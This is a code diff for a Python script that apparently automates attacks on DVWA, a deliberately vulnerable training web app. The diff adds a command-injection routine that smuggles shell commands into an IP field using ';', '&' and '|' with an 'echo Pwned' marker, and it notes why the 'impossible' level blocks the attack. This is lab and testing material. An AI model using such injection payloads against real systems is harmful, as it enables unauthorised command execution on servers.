@@ -183,14 +183,42 @@ def brute_force(session, url, level, username, password):
         r = s.post(f"{url}/vulnerabilities/brute/", data=data)
 
     # Verify
-    if "Welcome to the password protected area" not in r.text:  # noqa: SIM103  # pyright: ignore[reportPossiblyUnboundVariable]
+    return "Welcome to the password protected area" in r.text  # pyright: ignore[reportPossiblyUnboundVariable]
+
+
+def command_injection(session, url, level):
+    """Execute command injection tests against DVWA's Command Execution module."""
+    s = session
+
+    if level == "low":
+        data = {
+            "ip": "127.0.0.1; echo Pwned",
+            "Submit": "Submit",
+        }
+    elif level == "medium":
+        data = {
+            "ip": "127.0.0.1 & echo Pwned",
+            "Submit": "Submit",
+        }
+    elif level == "high":
+        data = {
+            "ip": "127.0.0.1|echo Pwned",
+            "Submit": "Submit",
+        }
+    elif level == "impossible":
+        # Not exploitable at this level.
+        # Input is split into four parts, and each must pass is_numeric,
+        # so only digits and dots reach the shell. Shell metacharacters
+        # (; | & ` $ ( ) > <) are rejected.
+        #
+        # Reference implementation:
+        # https://github.com/digininja/DVWA/blob/master/vulnerabilities/exec/source/impossible.php
         return False
 
-    return True
+    r = s.post(f"{url}/vulnerabilities/exec/", data=data)  # pyright: ignore[reportPossiblyUnboundVariable]
 
-
-def command_injection(session, url):
-    return False
+    # Verify
+    return "Pwned" in r.text
 
 
 def csrf(session, url):
@@ -338,7 +366,7 @@ def main():
             if name == "brute_force":
                 result = MODULES[name](session, args.url, args.security, args.username, args.password)
             else:
-                result = MODULES[name](session, args.url)
+                result = MODULES[name](session, args.url, args.security)
             elapsed = time.time() - start
 
             if result is False:
